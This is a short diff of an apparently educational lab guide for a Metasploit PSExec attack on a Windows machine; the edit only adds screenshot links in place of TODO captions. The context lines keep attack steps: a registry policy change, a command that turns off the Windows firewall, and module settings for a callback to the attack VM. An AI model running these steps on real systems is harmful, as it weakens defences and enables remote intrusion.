@@ -294,8 +294,9 @@ REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalA
 ```cmd
 netsh advfirewall set allprofiles state off
 ```
-<img width="" height="" alt="image" src="" />
->TODO: caption (firewall disabled)
+
+<img width="484" height="44" alt="image" src="https://github.com/user-attachments/assets/deb327ed-061f-4816-b29b-3c7042243b5e" />
+
  
 ### Configure the PSExec module in Metasploit
  
@@ -310,8 +311,8 @@ set LHOST <ATTACK_VM_IP>
 set LPORT <NON_DEFAULT_PORT>
 show options
 ```
-<img width="" height="" alt="image" src="" />
->TODO: caption (module configured, show options output)
+
+<img width="454" height="212" alt="image" src="https://github.com/user-attachments/assets/c89fea2d-1a64-48d5-94bf-da8531313f25" />
  
 ### Execute the module and verify the session
  
